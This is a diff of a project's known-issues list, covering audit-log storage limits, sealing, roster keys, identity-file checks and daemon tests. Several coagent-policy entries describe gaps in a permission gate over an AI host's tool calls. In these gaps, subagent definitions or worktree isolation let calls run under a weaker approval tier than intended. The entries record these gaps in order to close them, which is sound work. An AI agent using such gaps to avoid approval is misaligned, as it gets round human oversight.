+- [x] QA-m1 (audit-fix check, 2026-11-18): `try_set_limits` accepts a lowering that leaves the member's own seat without room for a checkpoint; every checkpoint is then refused until limits are raised. Owner's decision pending: extend the rule to the seat as a whole, or accept and document. — CLOSED in commit 13faa8d0b7aaf5403c870bfa3cddbac68b3d2c9a (M3 AUDIT-FIX2, the owner's answer "Close it before the beta"): `try_set_limits` keeps clause (A) and gains the seat clause: when a checkpoint is owed (a requested event not yet covered), the seat of the member's own slot plus one checkpoint (516 bytes, 1 record) must fit the new seat, in bytes and in records, else `LogFull` and the limits stay (tests/fix_qam1_seat.rs; tests/qa_fix.rs `qa_finding_*_seat_records` and `…_seat_bytes` edited by ruling to assert the fixed property; red row limits_strand_seat)
+  - Where: crates/coagent-audit/src/session.rs `try_set_limits` (rule (A) looks only at allowances owing a checkpoint) and `own_room` (the own-seat check of R4-m2, which also applies to allowance-paid checkpoints); shown by tests/qa_fix.rs `qa_finding_lowering_accepted_by_rule_a_blocks_an_allowance_paid_checkpoint_seat_records` and `…_seat_bytes` (they PASS while the weakness exists)
+  - Symptom: the check's example: seat limits (64 KiB, 512), six requesters covered by checkpoints they paid, one more request, no own record, own seat at 49 records; lowering the record limit to 49 per seat is accepted (`Ok(())`), then 10 of 10 checkpoints are refused `LogFull` although the payer's allowance has room (525, 1) of (4677, 3), and an own record is refused too; raising the limits back lets the next checkpoint through (a restart also does: the defaults return). A peer alone cannot cause it (it needs the member's own limit change; no re-add). docs/AUDIT.md "Limits, stated" now says so
+  - Why deferred: the owner's decision (extend rule (A) with a clause for the seat as a whole, or accept and document); this notes round changes no code under `src/`
+  - Discovered: 2026-11-18 by the audit-fix check (QA-m1)
+- [x] For the daemon lane: after every `resume` call `try_set_limits` with the daemon's own limits; if refused, offer the limits that were in force before the restart (they must therefore be kept by the daemon); until the daemon does this, a restart can leave a requester's owed checkpoint refused (audit-fix2, the resume-defaults state) — CLOSED in commit 0155456c6c789e1d91ec161d57d9257fa2bbe4c9 (M3 AUDIT-FIX3, the owner's answer "Close it before the beta"): the state is closed in the audit crate, so neither the daemon's second step nor kept limits are needed for correctness (what remains for the daemon is the `resume` entries above: re-offer its own limits and read `limits()` back). `try_set_limits` caps every offer so that no part of the member's own space has more room than the defaults give: after the per-component cap, the defaults clause lowers the seat bytes of an offer whose own seat's bytes (a seat less one byte per record) would exceed the defaults' own seat's bytes (5,068,886), records kept; so every limit ever in force is at most the defaults in every part and the defaults a restart brings have room for every owed checkpoint accepted before it (tests/fix_qam1_seat.rs `fix3_no_accepted_limit_gives_any_part_more_room_than_the_defaults` and property P4, the property's resume-defaults carve-out removed and quarantined in tests/quarantine/fix3_resume_defaults_recogniser.rs.txt; the pin `qam1_finding_resume_defaults_*` and tests/qa_fix2.rs `qa2_finding_n1_and_resume_defaults_*` edited by ruling to assert the fixed property; red row limits_above_defaults)
+  - Where: crates/coagent-audit/src/session.rs `resume` / `resume_with_anchor` (limits start at `StoreLimits::default()` without the limit rule), `StoreLimits::own_reserved` (a seat minus one byte per record, so fewer records give an allowance more bytes), `try_set_limits` clause (A); shown by tests/fix_qam1_seat.rs `qam1_finding_resume_defaults_leave_an_owed_checkpoints_payer_without_room` (passes while the state exists)
+  - Symptom: limits with the default bytes and fewer records (e.g. three quarters of the default records: allowance 362,574 bytes against the defaults' 362,063) are accepted; requests under them fill an allowance to (361,780 bytes, 688 records), each keeping one checkpoint's room under those limits; after `resume` (defaults) 3 of 3 checkpoints are refused `LogFull` because the payer has no room (R5-m1's effect), and `try_set_limits(defaults)` is refused by clause (A); offering the limits in force before the restart is accepted and the next checkpoint is `Ok`. Present at e354118, before M3 AUDIT-FIX2 (the seat clause neither causes nor closes it). A peer alone cannot cause it (the member's own limit change, then a restart). Found by the generated property `qam1_prop_*` at 1,024 cases in release (shrunk schedule in STATUS_M3_AUDIT_FIX2.md). CORRECTED 2026-11-18 (check of audit-fix2, QA2-m1): the two steps above do NOT end it in one combined state, N1's state (the member re-added into a used slot) together with this one: the defaults are refused (the payer has no room) and the limits before the restart are refused too (the seat has no room); the check's example (the check's figures): limits before the restart (40,619,920 bytes, 16,000 records), seat after the re-add (3,521,619, 3,078); after `resume` both refused; a third limit (40,779,920 bytes, 24,792 records: default bytes, records just above the seat) accepted and the checkpoint then stored (tests/qa_fix2.rs `qa2_finding_n1_and_resume_defaults_together_neither_named_remedy_works`, passes while it exists). The same third-limit search is the recovery if the kept limits are lost (QA2-n3; docs/AUDIT.md "Changing the limits"). The doc comment of `try_set_limits` (src/session.rs, "offering the limits in force before the restart ends it") is not edited in this round (src frozen) and is incomplete for that state until audit-fix3
+  - Why deferred: RULING (Friday, 2026-11-18, audit-fix2 addendum 1): stated, not fixed in the audit crate; the remedy belongs to the caller that restarts the log (the daemon is not built). The generated property counts exactly this state (tests/fix_qam1_seat.rs `resume_defaults_state`, `qam1_the_resume_defaults_recogniser_is_exactly_that_state`). Whether it should instead be closed in the audit crate is a question for the independent check. SUPERSEDED IN PART (Friday, 2026-11-18, audit-fix2 addendum 2): "the remedy is the caller's" is withdrawn as the final answer; the crate-side rule is planned (audit-fix3, the next entry) and this entry stays open until it lands
+  - Discovered: 2026-11-18 during M3 AUDIT-FIX2 (section 2 item 4)
+- [x] audit-fix3 (planned): try_set_limits never gives any part of the own space more room than the defaults give; removes the resume-defaults state and QA2-m1 (check of audit-fix2, section 5) — CLOSED in commit 0155456c6c789e1d91ec161d57d9257fa2bbe4c9 (M3 AUDIT-FIX3, the owner's answer "Close it before the beta"): `try_set_limits` caps every offer so that no part of the member's own space has more room than the defaults give: after the per-component cap, the defaults clause lowers the seat bytes of an offer whose own seat's bytes (a seat less one byte per record) would exceed the defaults' own seat's bytes (5,068,886), records kept; so every limit ever in force is at most the defaults in every part and the defaults a restart brings have room for every owed checkpoint accepted before it (tests/fix_qam1_seat.rs `fix3_no_accepted_limit_gives_any_part_more_room_than_the_defaults` and property P4, the property's resume-defaults carve-out removed and quarantined in tests/quarantine/fix3_resume_defaults_recogniser.rs.txt; the pin `qam1_finding_resume_defaults_*` and tests/qa_fix2.rs `qa2_finding_n1_and_resume_defaults_*` edited by ruling to assert the fixed property; red row limits_above_defaults)
+  - Where: crates/coagent-audit/src/session.rs `try_set_limits`, the cap step (each component is capped at the default, but the own seat is a seat minus one byte per record, so default bytes with fewer records give each allowance and the free part MORE bytes than the defaults); `StoreLimits::own_reserved`
+  - Symptom: after `resume` (defaults) a requester's owed checkpoint can be refused (the resume-defaults state, the daemon-lane entry above); together with N1's state neither caller step ends it (QA2-m1). The check's prototype (lower the offered bytes so that the own seat's bytes never exceed the defaults') makes both unbuildable; every gate, qa_fix, R5-m1 test and the 1,024-case property with the carve-out off passed in its copy; only the tests that exist to show the state failed (the pin, the recogniser test, `qa2_finding_n1_and_resume_defaults_*`)
+  - Why deferred: RULING (Friday, 2026-11-18, audit-fix2 addendum 2): nothing under `src/` changes in the notes round; the rule is a separate small round with its own short check, after the merge of m3-audit-fix2 (its brief to come)
+  - Discovered: 2026-11-18 by the check of audit-fix2 (QA2-m1, QA2-n4, its section 5)
+- [ ] QA-n4 (audit-fix check, 2026-11-18): the edited R5-m1 gate test prints a refused lowering as if it were applied (cosmetic)
+  - Where: crates/coagent-audit/tests/gate_r5.rs `r5_finding_a_payer_that_cannot_pay_blocks_every_later_checkpoint`, its `eprintln!` (lines 638-647 of the check's tree): prints "V lowers its records to 26 … of (8179, 13)", the test's own variable `low`, although the member refused it
+  - Symptom: the printed line misleads a reader; no assertion is affected
+  - Why deferred: gate file, not edited beyond the three ruled edits (the check, QA-n4: cosmetic)
+  - Discovered: 2026-11-18 by the audit-fix check (QA-n4)
+- [ ] coagent-audit: a roster fork whose conflict-slot write fails is answered `Store`, not `Fork` with its evidence
+  - Where: crates/coagent-audit/src/session.rs `roster_refused` (the conflict-slot `write(...)?`)
+  - Symptom: when the store refuses the write of the FIRST roster conflict, `apply_roster` returns `AuditError::Store` and the caller does not get the fork evidence in that answer (design 07 §1.7 step 3: evidence is ALWAYS part of what the caller gets back). Nothing wrong is stored; offering the version again gives `Fork` and stores it. Unchanged by M3 AUDIT-FIX (the same order as before); counted by tests/fix_r5m2_roster_check_first.rs ("fork whose conflict-slot write failed")
+  - Why deferred: not R5-m1 or R5-m2; no feature beyond the two fixes in this round
+  - Discovered: 2026-11-18 during M3 AUDIT-FIX (item 1)
+- [ ] A removed person can be re-proposed under the same signing key with a new Noise key
+  - Where: crates/coagent-roster/src/lib.rs `check_proposal_shape` (I-6 compares key ids only); same gap as R2-11 above
+  - Symptom: a guest proposes a device whose `sign_pub` equals a removed entry's; its key id differs, so I-6 does not refuse it
+  - Why deferred: the roster keeps only key ids of removed entries, not their keys; closing it needs a design decision (keep removed keys, or refuse at the starter's intake from the daemon's records)
+  - Discovered: 2026-11-17 during M3 ROSTER
+- [ ] Proposals are signed in the Roster domain with a nested label (work-around)
+  - Where: crates/coagent-roster/src/proposal.rs `proposal_message`
+  - Symptom: none (cross-domain tests pass both ways); the real `SignDomain::Proposal` is a REQUEST to coagent-crypto
+  - Why deferred: crates/coagent-crypto/src/identity.rs is being edited on the m3-audit branch; change after it merges (one function here)
+  - Discovered: 2026-11-17 during M3 ROSTER
+- [ ] The relay's TLS key is not wiped from memory on drop
+  - Where: crates/coagent-relay/src/tls.rs (`TlsIdentity.key_pkcs8`, `IdentityBlob`), crates/coagent-cli/src/identity_stdin.rs and identity_file.rs (read buffers)
+  - Symptom: key bytes stay in freed memory after the identity, a blob, or a read buffer is dropped (the key protects the relay's place, not content)
+  - Why deferred: needs a `zeroize` dependency line in both crates (forbidden to this lane without a request); recorded as a REQUEST in STATUS_M1_RELAY_IDENTITY.md
+  - Discovered: 2026-11-17 during M1 RELAY-IDENTITY
+- [ ] `--identity-file` on Windows is refused; `--identity-stdin` and the whole relay/CLI are untested on Windows
+  - Where: crates/coagent-cli/src/relay_cmd.rs (`#[cfg(not(unix))] file_identity`), crates/coagent-cli/src/identity_file.rs (`#[cfg(unix)]`)
+  - Symptom: no permission checks exist for Windows ACLs; the `cfg(not(unix))` branch has never been compiled
+  - Why deferred: needs the owner's Windows machine (addendum 06 section 7)
+  - Discovered: 2026-11-17 during M1 RELAY-IDENTITY
+- [ ] Identity-file owner check not run against a real second user
+  - Where: crates/coagent-cli/tests/identity_file.rs `an_identity_file_owned_by_another_user_id_is_refused` (passes a different expected uid into the real check)
+  - Symptom: the refusal of a file truly owned by another account is reasoned, not observed
+  - Why deferred: needs a second account and elevated rights (`sudo chown` of a scratch file), not available to the seat
+  - Discovered: 2026-11-17 during M1 RELAY-IDENTITY
+- [ ] Identity-file directories above the parent are not checked; a parent that is a symbolic link is judged by its target
+  - Where: crates/coagent-cli/src/identity_file.rs `load_or_create` (`fs::metadata(dir)`)
+  - Symptom: a writable grandparent lets another user swap the (0700) parent directory between runs
+  - Why deferred: addendum 06 section 4.2 names only the parent; the conservative extension (walk to `/`, as ssh does) is a design question in STATUS
+  - Discovered: 2026-11-17 during M1 RELAY-IDENTITY
+- [ ] Creating an identity file needs a filesystem with hard links
+  - Where: crates/coagent-cli/src/identity_file.rs `create` (`fs::hard_link`, used because `rename` replaces an existing name)
+  - Symptom: on FAT/exFAT and some network filesystems creation fails with "could not link the new identity file" (fails closed; nothing is left behind)
+  - Why deferred: an exclusive rename (`renameat2(RENAME_NOREPLACE)` / `renamex_np(RENAME_EXCL)`) needs `unsafe` or a new dependency
+  - Discovered: 2026-11-17 during M1 RELAY-IDENTITY
+- [ ] Identity-file leftover cleanup compares names case-sensitively on a case-insensitive file system
+  - Where: crates/coagent-cli/src/identity_file.rs `is_temp_name_of` / `remove_leftovers` (second gate R2-6)
+  - Symptom: on APFS, `--identity-file <dir>/RELAY.IDENTITY` loads `relay.identity` but leaves `.relay.identity.tmp-<pid>-<nanos>` in place (fails safe: kept, holding a key, until a start uses the original spelling); on Linux, lossy UTF-8 names could make two non-UTF-8 names match (REASONED)
+  - Why deferred: a correct fix needs the file system's own name comparison (or comparing inodes of the final name); out of the merge's scope; documented in the CLI README "Known limits"
+  - Discovered: 2026-11-17 by the second M1 RELAY-IDENTITY gate
+- [ ] Equivalent or cosmetic survivors of the second identity gate
+  - Where: crates/coagent-relay/src/tls.rs header parse (N07: a CR LF v3 line); identity_file.rs `remove_leftovers` removal error (N26); identity_stdin.rs deadline message byte count (N33) (second gate R2-8)
+  - Symptom: a CR LF line is reported as an unknown version (refused, misleading reason); an unlink failure in the user's own 0700 folder is untested; the byte count in the deadline message is not asserted
+  - Why deferred: judged equivalent or cosmetic by the gate; no security effect
+  - Discovered: 2026-11-17 by the second M1 RELAY-IDENTITY gate
+- [ ] Help text describes an access-control entry as "a line beginning with a number"
+  - Where: crates/coagent-cli/src/args.rs `USAGE`, CLI README (second gate R2-9)
+  - Symptom: the real `ls -le` line is indented (` 0: group:everyone allow read`), and `ls -l` shows `-rw-------@` (extended attribute) or `-rw-------+`; plain enough, not exact
+  - Why deferred: text only; the README "Known limits" now shows the real form
+  - Discovered: 2026-11-17 by the second M1 RELAY-IDENTITY gate
+- [ ] coagent-policy: this product's own MCP tools other than `share`/`send` have no known-tools entry
+  - Where: crates/coagent-policy/src/known.rs `KNOWN_TOOLS`; docs/POLICY.md §3a
+  - Symptom: when the product's MCP server is built (design 03 §3.5: a `wait` tool and others), each of its tools other than `share`/`send` is strict (T3, every time) until it is given its own entry; none exists in the tree on 2026-11-18, so none could be entered
+  - Why deferred: the tools do not exist yet; Friday's ruling is one entry per tool that exists in the tree
+  - Discovered: 2026-11-18 during M2 POLICY-STRICT
+- [ ] coagent-policy: named subagent calls are strict until the host states whether the hook runs for a teammate's tool calls
+  - Where: crates/coagent-policy/src/known.rs `subagent_place` (the `name` check); docs/POLICY.md §3a
+  - Symptom: every `Agent`/`Task` call with a `name` field asks every time on a red card (`PossibleTeammate`), whatever `isolation` holds, so an ordinary named local subagent call is never batched or session-approved
+  - Why deferred: no source states whether this gate's `PreToolUse` hook runs for an agent-team teammate's tool calls, and the gate cannot know whether agent teams are on; Friday ruled 2026-11-18 that it stands as built and the cost is accepted for now
+  - Discovered: 2026-11-18 during M2 POLICY-STRICT (STOP question 1)
+- [ ] coagent-policy: "no `isolation` field means local" reads only the subagent CALL; a helper's own definition can also set its isolation, which the gate cannot see
+  - Where: crates/coagent-policy/src/known.rs `ABSENT_ISOLATION` / `subagent_place`; docs/POLICY.md §3a (the subagent tool)
+  - Symptom: the host's tools reference (saved 2026-11-18, `coagent/tools/tmp/m2-policy-strict/tools-reference_2026-11-18.md:35`) links `isolation: worktree` to the subagent definition's frontmatter fields, so an `Agent`/`Task` call with no `isolation` can still run isolated as its `subagent_type`'s definition says; whether a definition can say `remote` is not known. If it can, `Agent {"prompt": …, "subagent_type": "<such a definition>"}` gets the ordinary T2 card for a remote run (not shown reachable)
+  - Why deferred: needs the host's subagent-definition documentation read and a real-host measurement; owner's decision: treat every helper call with a custom agent type as strict, or accept
+  - Discovered: 2026-11-18 by the independent check of M2 POLICY-STRICT (S-2)
+- [x] coagent-policy (check N-1): `EnterPlanMode` is taught at T2. Design 03 §5.1 puts "permission-mode changes" at T3, but entering plan mode only restricts. It was T2 on main (not lowered), and the brief names it. — ACCEPTED for now (no change), 2026-11-18; also under the owner's DESIGN QUESTIONS
+- [x] coagent-policy (check N-2): `TaskCreate`/`TaskUpdate` are "the session's own task list". With agent teams on, the host's task list is shared with teammates, and a teammate can then pick up work from it. Teammates can only be started by a strict call (a named `Agent`/`Task`), so this is no new path. Still, "starts no work outside the session" is not literally true in team mode. — ACCEPTED for now (no change), 2026-11-18
+- [x] coagent-policy (check N-3): a LOCAL call with `isolation: "worktree"` makes the host create a git worktree (a write the gate does not see) on an ordinary T2 card, batchable and session-approvable. This is the brief's ruling and the same as main (not lowered). The subagent's own later calls are still gated. — ACCEPTED for now (no change), 2026-11-18
+- [ ] coagent-audit (check of audit-fix3, QA3-n1): a store filled under an older build (before the defaults clause) would come back with no remedy
+  - Where: crates/coagent-audit/src/session.rs `try_set_limits` (the cap and clause (A)); docs/AUDIT.md "Restart"
+  - Symptom: limits are not stored and `resume` installs the defaults; a store filled by a build from before the defaults clause, under an offer with fewer records, can hold a payer's allowance above the defaults' allowance. On this build it comes back in the old resume-defaults state, and the old remedy (re-offering the earlier limits) is gone: every offer is now capped to at most the defaults in every part, so clause (A) refuses them all and the owed checkpoint stays refused (argued by reading, not built)
+  - Why deferred: no such store exists yet (no daemon has shipped); decide before any release that could meet a store from an older build
+  - Discovered: 2026-11-19 by the check of audit-fix3 (QA3-n1)
+- [ ] coagent-audit (check of audit-fix3, QA3-n2): the branch's grid test of the defaults clause starts at 8 records per seat and uses multiples of 8 only
+  - Where: crates/coagent-audit/tests/fix_qam1_seat.rs `fix3_no_accepted_limit_gives_any_part_more_room_than_the_defaults`
+  - Symptom: records 0..7, values that are not multiples of 8 and `usize::MAX` extremes are covered only by the check's sweep (`m1_review/gate_audit_fix3_tests/qa_fix3_addon.rs` and `qa3_arith.*` in Friday's tree, all passing: 389,240 offers), not by a test in this repository
+  - Why deferred: coverage only, no fault found; the notes round permits no test logic change. Extend the grid in a later round
+  - Discovered: 2026-11-19 by the check of audit-fix3 (QA3-n2)
+- [ ] coagent-audit (check of audit-fix3, QA3-n3): the pin's name still describes the old fault
+  - Where: crates/coagent-audit/tests/fix_qam1_seat.rs `qam1_finding_resume_defaults_leave_an_owed_checkpoints_payer_without_room`
+  - Symptom: the pin now asserts the fix (after `resume` the payer has room and the defaults are accepted), but its name says the defaults leave the payer without room
+  - Why deferred: a rename was not ruled (naming only)
+  - Discovered: 2026-11-19 by the check of audit-fix3 (QA3-n3)
+- [ ] D-S1 (M3 AUDIT-SEAL, design 10 §2.1; daemon lane): the daemon's seal policy may be driven only by the owner's command, time, or the member's own free part or own seat reaching a threshold
+  - Where: daemon (not built); crate side `SessionAudit::seal_export` / `seal_commit`
+  - Symptom: a policy that sealed when a PEER's seat filled, on a requested allowance, or on any peer message would let a peer make the member's computer write a new file of up to 64 MiB whenever it likes ("one party fills another party's storage", one level out). Inside the crate no input path seals (property S4, red control `seal_on_receive`); the crate cannot see why its caller seals
+  - Why deferred: a precondition of daemon wiring, not this crate's (ruling R3); needs a daemon test
+  - Discovered: 2026-11-19 during M3 AUDIT-SEAL (design 10 D-S1)
+  - BUILT in coagent-audit-host at 1135e113c86e8b5595d03ffa84ebc0e8d558cf1b: `SealTrigger` has exactly the constructors owner command, timer, own free part at a threshold, own seat at a threshold (none carries a peer's key, seat, allowance or message); the host admits a trigger only if the owner's settings turn it on and the clock or the member's OWN usage says so, and `AuditHost::due` reads nothing else; default policy the owner's command only (COORDINATOR'S DEFAULT, open for the owner, DQ-S1) (tests/triggers.rs; red row seal_on_peer_seat); open until the daemon calls it
+  - CORRECTED 2026-11-21 (AUDIT-HOST addendum 1, the independent check's M-1) in commit 183191e81646f40ec67688738dce013fe58eb24a: the line above was wrong for `OwnSeatAt`: it measured the whole own seat (`seat_usage` of the own slot), which includes every member's requested allowance, so one member's recording requests alone made a 1 % own-seat trigger due (when the owner had turned it on; off by default). Now `OwnSeatAt` measures what the owner alone caused (`SessionAudit::free_usage`: the free part and the own checkpoints it pays for) against the whole own seat; members' allowances and other authors' records are never counted (tests/triggers.rs `m1_member_requests_never_make_the_own_seat_trigger_due`; red row own_seat_counts_requests); still open until the daemon calls it
+  - 2026-11-25: wired by AUDIT-WIRE for the owner's command; `due()` and the other triggers not wired (DQ-S1)
+- [ ] D-S2 (M3 AUDIT-SEAL, design 10 §2.2; daemon lane): no other mutating call on the member between `seal_export` and `seal_commit`
+  - Where: daemon (not built)
+  - Symptom: an interleaved call (an inbound message processed inside the window) makes the commit `SealStale`, a safe refusal (nothing written, nothing lost); a peer that keeps sending could otherwise make every seal stale. Inbound messages are to be queued for the window, bounded by the channel's own limits (D3)
+  - Why deferred: daemon lane (ruling R3)
+  - Discovered: 2026-11-19 during M3 AUDIT-SEAL (design 10 D-S2)
+  - BUILT in coagent-audit-host at 1135e113c86e8b5595d03ffa84ebc0e8d558cf1b: between `seal_export` and `seal_commit` (`AuditHost::seal_begin` .. `seal_finish`) no call reaches the member; calls wait in a queue of at most 256 calls and 4 MiB and are told `Busy` at the bound (nothing dropped); `drain` applies them after the commit; a stale plan is made again once, then reported (tests/window.rs, src/tests/guards.rs; red rows seal_interleaved, queue_unbounded); open until the daemon calls it
+  - 2026-11-25: wired by AUDIT-WIRE for the owner's command; `due()` and the other triggers not wired (DQ-S1)
+- [ ] D-S3 (M3 AUDIT-SEAL, design 10 §2.2, §2.8; daemon lane): persist `plan.bundle` durably and save `plan.post_anchor` as "pending" BEFORE `seal_commit`; promote it after
+  - Where: daemon (not built); docs/AUDIT.md §1B restart table
+  - Symptom: without the pending anchor a restart after the commit put is refused by the current anchor and must fall back to plain `resume` (no loss detection, R4-m3's limit); without the durable file the records the seal removes exist nowhere else
+  - Why deferred: daemon lane (ruling R3)
+  - Discovered: 2026-11-19 during M3 AUDIT-SEAL (design 10 D-S3)
+  - BUILT in coagent-audit-host at 1135e113c86e8b5595d03ffa84ebc0e8d558cf1b: the plan's bundle is written durably to `archive/seg-<k>-<n>.bundle` and read back, and `plan.post_anchor` saved as `anchors/pending`, BEFORE `seal_commit`; the pending anchor is promoted after it; `open` tries pending first, then current; any commit error other than `SealStale` re-opens the store from disk (P-7); every row of design 10 §2.8 is a test through the host (src/tests/restart_table.rs, src/tests/stop_anywhere.rs; red rows commit_before_file_durable, pending_anchor_not_saved, anchor_promoted_before_commit, commit_error_keeps_member); open until the daemon calls it
+  - 2026-11-25: wired by AUDIT-WIRE for the owner's command; `due()` and the other triggers not wired (DQ-S1)
+- [ ] DQ-S2 (M3 AUDIT-SEAL, design 10 §7.2; daemon lane, the owner for the default): archive retention of sealed segment files
+  - Where: daemon (not built)
+  - Symptom: each seal produces a file of up to 64 MiB outside the store; how many are kept per session, where, and whether old ones are deleted or offered for export is not decided (the files are outside the crate, like D7)
+  - Why deferred: daemon lane and the owner (ruling R3)
+  - Discovered: 2026-11-19 during M3 AUDIT-SEAL (design 10 DQ-S2)
+- [ ] DQ-S1 (open question, for the owner with the daemon and interface lanes): the daemon's default seal policy
+  - Where: daemon (not built)
+  - Symptom: which of {the owner's command, a timer, the free part at x %} is the default, and is the owner asked first? D-S1 constrains it but does not choose
+  - Why deferred: a product choice (ruling R3: not this build)
+  - Discovered: 2026-11-19 during M3 AUDIT-SEAL (design 10 DQ-S1)
+- [ ] DQ-S5 (open question, for the design owner): should a single-file `verify` refuse a format-3 file whose `own_start` it cannot link?
+  - Where: crates/coagent-audit/src/bundle.rs `verify`
+  - Symptom: built as design 10 chose: no; one file proves "from n₀ + 1 on", and linking is `verify_segments`'s job (strictness against usefulness of a lone file)
+  - Why deferred: the design owner's choice (brief §7: not this build)
+  - Discovered: 2026-11-19 during M3 AUDIT-SEAL (design 10 DQ-S5)
+- [ ] DQ-S6 (open question, for the design owner): re-anchoring (A-m6) and seals
+  - Where: crates/coagent-audit/src/session.rs `join_author`, `archive_and_release`
+  - Symptom: a joiner's stale anchor still leaves events as `Gap`; unchanged by seal and continue, but seals make re-anchoring more visible (see the re-anchoring entry above)
+  - Why deferred: brief §7 (re-anchoring not this build)
+  - Discovered: 2026-11-19 during M3 AUDIT-SEAL (design 10 DQ-S6)
+- [ ] coagent-audit (M3 AUDIT-SEAL): a `seal_commit` whose in-memory rebuild fails AFTER the commit put returns that error with the member to be restarted
+  - Where: crates/coagent-audit/src/session.rs `seal_commit` step (c)
+  - Symptom: the rebuild reads the logical view of a store that was consistent a moment before, so it cannot fail from a store this crate wrote (no test or generated state reached it outside red controls); if it ever did, the Segment record is already stored (the seal is committed), the call returns the rebuild's error and the member object must be dropped and the store resumed (`resume_with_anchor(plan.post_anchor)` accepts it)
+  - Why deferred: rebuilding into a second member before the put would need a second copy of the store (`Store` has no `Clone`); recorded, not reachable
+  - Discovered: 2026-11-19 during M3 AUDIT-SEAL
+- [x] coagent-daemon (check of daemon r6, R6-2): clearing row 54's clock on a forward acknowledgement is untested
+  - Where: crates/coagent-daemon/src/recovery.rs `on_inbound`, the refill on an acknowledgement that moves forward (`self.skips_spent_at = None;`, around :1969-1973 at 242de86)
+  - Symptom: a mutant that refills the budget on a forward acknowledgement but leaves the clock running survives every branch test and the check's G6-1/G6-2; worst effect one extra RESYNC 15 s after a budget that was spent and then refilled (never stops a sender; an honest pair never spends the budget)
+  - Why deferred: Note of the check (GO WITH NOTES); addendum 13 changes no file under src/ and asks only for this entry; a test that kills the mutant belongs to a later round
+  - Discovered: 2026-11-19 by the independent check of daemon r6 (head 242de86), R6-2
+  - Resolved: DAEMON-NOTES at abc4536 (test `tests/dn_recovery.rs` `a_forward_ack_clears_row_54s_clock`; the planted copy that leaves `skips_spent_at` is red)
+  - 2026-11-25 DAEMON-NEXT at db7a737 (FR-1 (b)): now a permanent row: `COAGENT_RED_DN=refill_keeps_spent_clock` in `scripts/red-controls-daemon.sh`
+- [ ] coagent-daemon (check of daemon r6, R6-3): row 54's clock is counted under the name "T-RTO", the same name as the in-flight clock (row 38)
+  - Where: crates/coagent-daemon/src/recovery.rs tick, the RESYNC cause name (around :2227-2237 at 242de86); docs/DAEMON.md row 54
+  - Symptom: design 09 §6 rule 3 (isolation) asks a test to assert which clock fired; a `resyncs["T-RTO"]` count cannot tell row 54's clock from the in-flight clock by name (the check told them apart by the state before the tick)
+  - Why deferred: Note of the check; documented in row 54, so not a defect; give the clock its own name (the check suggests "T-SKIPS") in a later round
+  - Discovered: 2026-11-19 by the independent check of daemon r6 (head 242de86), R6-3
+- [ ] coagent-daemon (check of daemon r6, R6-4): cost of row 54's clock under a sustained hostile peer is bounded at about 15.5 frames/s (the check's figure)
+  - Where: crates/coagent-daemon/src/recovery.rs row 54 clock and pump (around :1157-1177 at 242de86)
+  - Symptom: the check measured (its G6-1, 12 cycles): one RESYNC, one re-attach and at most 256 skips per cycle of about 15.7 s; 3116 frames in 201.6 s toward the peer, 15.5 frames/s, the same order as T-RTO's existing cost and far under R5-4's full/room pairs. The figure is the check's measurement, not the builder's
+  - Why deferred: Note of the check, bounded, no action asked; recorded so the cost is known if limits are tuned later
+  - Discovered: 2026-11-19 by the independent check of daemon r6 (head 242de86), R6-4
+- [x] coagent-daemon (check of daemon r6, R6-5): the generated hostile-peer property draws no peer messages and no peer-started key exchanges
+  - Where: crates/coagent-daemon/tests/recovery_model.rs `v5_v4_a_hostile_peers_positions_and_acknowledgements_never_leave_a_wait_without_a_clock` (alphabet around :3309-3363 at 242de86)
+  - Symptom: the branch's property never sends sequenced messages or key exchanges from the hostile peer; the check's G6-3 (tests/gate_r6_model.rs, added under addendum 13) adds messages (297 over 120 seeds, green); a key exchange started by a hostile peer while the budget is spent remains untested (reasoned only: `install` clears the clock, the first position refills, row 27 covers the wait)
+  - Why deferred: Note of the check; addendum 13 adds only the check's file; a peer-started key exchange in the generator belongs to a later round
+  - Discovered: 2026-11-19 by the independent check of daemon r6 (head 242de86), R6-5
+  - Resolved: DAEMON-NOTES at abc4536 (test `tests/dn_recovery.rs` `hostile_peer_messages_and_key_exchanges_never_leave_a_wait_without_a_clock`: 120 seeds, peer messages and peer-started key exchanges, also while the budget is spent; red by hand with `no_retransmit_timer`)
+  - 2026-11-25 DAEMON-NEXT at db7a737 (FR-1 (b)): now a permanent row: `COAGENT_RED_DAEMON=no_retransmit_timer` on `dn_recovery` in `scripts/red-controls-daemon.sh`
+- [ ] coagent-daemon tests: the gate's `gr2::r2_g2_bulky_audience_must_not_stall_the_inbox` can fail under heavy machine load ("timed out after 30s waiting for: 41 unread")
+  - Where: crates/coagent-daemon/tests/gate/gr2.rs (the round-2 check's file, kept byte for byte), its hostile peer `tests/gate/gate_hostile`
+  - Symptom: the hostile peer floods 40 × 60 KB (about 2.4 MB) and keeps no outbox; the relay refuses a sender whose channel holds more than its 2 MiB allowance unacknowledged (PROTOCOL.md "Reservation rule", `error full`), and the refused frame is never re-sent. Under load the receiver acknowledges more slowly and fewer than 41 arrive. Cause proven in daemon A3 (SIGSTOP diagnostic, `coagent/_quarantine_2026-11-17/m1-daemon-a3/zz_diag_flood.rs`: 35 of 41). Seen again 2026-11-19 19:51 in `scripts/check.sh` at `563e9e1` while three heavy runs shared the machine: B received messages 1..35 of 41; the same test alone passed twice right after (2.1 s, 2.0 s). Not a daemon defect: an honest daemon keeps unacknowledged messages and re-sends
+  - Why deferred: the gate's file is the check's and is not edited; a fix (the hostile peer re-sending on `full`, or flooding in acknowledged batches) is a change to the check's test for the check to make or rule on
+  - Discovered: 2026-11-17 during daemon A3 (recorded then in STATUS only); entered here 2026-11-19 during daemon addendum 13
+- [ ] coagent-roster (M3 DEPUTY): `admit_view` repeats `admit`'s observer list instead of sharing it
+  - Where: crates/coagent-roster/src/deputy.rs `admit_view` (the "observer rules of `admit`" match) and src/lib.rs `admit` (its `observer_forbidden` match)
+  - Symptom: two copies of one list; a later change to one (a new observer-forbidden kind) would not reach the other, and a roster observer and a provisional observer would then be treated differently. Today both lists are equal (request.new, grant.proposed, member.propose, chat.msg not to people), and `deputy_roles.rs` checks the provisional-observer half
+  - Why deferred: sharing the list means editing `admit`, which the deputy brief forbids changing (and addendum 0 §6.2 closes the list of what this lane may touch)
+  - Discovered: 2026-11-20 during M3 DEPUTY (design question 5 in STATUS_M3_DEPUTY.md)
+- [x] coagent-roster (M3 DEPUTY): a member that joined after a proposal's version cannot check an earlier admission that names it — RESOLVED 2026-11-20 (ROSTER-SETTLE, owner ruling "a — Your next change settles it": every version that carries a grant carries its own number as the epoch, so every starter version voids the admissions and an admission's proposal always names the current version, which every member holds; `tests/settle.rs` G3, G4)
